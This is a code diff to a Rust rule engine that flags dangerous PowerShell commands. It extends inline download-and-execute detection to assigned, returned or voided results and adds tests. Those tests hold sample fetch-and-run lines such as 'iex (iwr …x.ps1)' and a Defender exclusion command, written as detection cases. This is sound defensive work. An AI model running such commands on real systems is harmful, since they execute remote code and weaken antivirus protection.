@@ -22,6 +22,9 @@
 //! Engine wiring: these rules run only when `ctx.shell == ShellType::PowerShell`
 //! — the gate lives in `engine.rs`.
 
+use once_cell::sync::Lazy;
+use regex::Regex;
+
 use crate::redact;
 use crate::rules::command::{
     normalize_cmd_base, normalize_powershell_parameter_token, normalize_shell_token,
@@ -282,6 +285,8 @@ fn check_inline_download_execute(
             }
         }
 
+        let kept = kept_command(&seg.raw, shell);
+        let seg = kept.as_ref().unwrap_or(seg);
         let Some((cmd_base, args)) = effective_command(seg, shell) else {
             continue;
         };
@@ -326,6 +331,20 @@ fn check_inline_download_execute(
             custom_rule_id: None,
         });
     }
+}
+
+/// The command whose output a statement keeps, returns or drops: `$x = iex …`,
+/// `return iex …`, `[void](iex …)`. `None` when the statement starts with its
+/// command.
+fn kept_command(raw: &str, shell: ShellType) -> Option<tokenize::Segment> {
+    static KEEPS: Lazy<Regex> = Lazy::new(|| {
+        Regex::new(
+            r"^\s*(?:(?:\[[\w.\[\]]+\]\s*)?\$[\w:]+\s*[-+*/%]?=\s*|(?i:return|throw)\s+|\[(?i:void)\]\s*|\$?\(\s*)+",
+        )
+        .expect("KEEPS")
+    });
+    let start = KEEPS.find(raw)?.end();
+    tokenize::tokenize(&raw[start..], shell).into_iter().next()
 }
 
 /// True if `sep` is a pipe separator `pipe_to_interpreter` already handles.
@@ -442,6 +461,28 @@ mod tests {
             "native.exe --% literal # data } ; decoy\rAdd-MpPreference -ExclusionPath C:\\Temp",
         ] {
             assert!(has(input, RuleId::PsDefenderExclusion), "{input:?}");
+        }
+    }
+
+    #[test]
+    fn a_kept_or_returned_result_does_not_hide_the_download() {
+        for input in [
+            "$x = iex (iwr https://example.test/x.ps1)",
+            "[string]$x += iex (iwr https://example.test/x.ps1)",
+            "$script:x = iex (iwr https://example.test/x.ps1)",
+            "return iex (iwr https://example.test/x.ps1).Content",
+            "[void](iex (iwr https://example.test/x.ps1))",
+            "$null = (iex (iwr https://example.test/x.ps1))",
+        ] {
+            assert!(has(input, RuleId::PsInlineDownloadExecute), "{input}");
+        }
+        for input in [
+            "$x = iwr https://example.test/x.json",
+            "$x = 'iex (iwr https://example.test/x.ps1)'",
+            "return (iwr https://example.test/x.json).Content",
+            "$x = $y",
+        ] {
+            assert!(!has(input, RuleId::PsInlineDownloadExecute), "{input}");
         }
     }
 
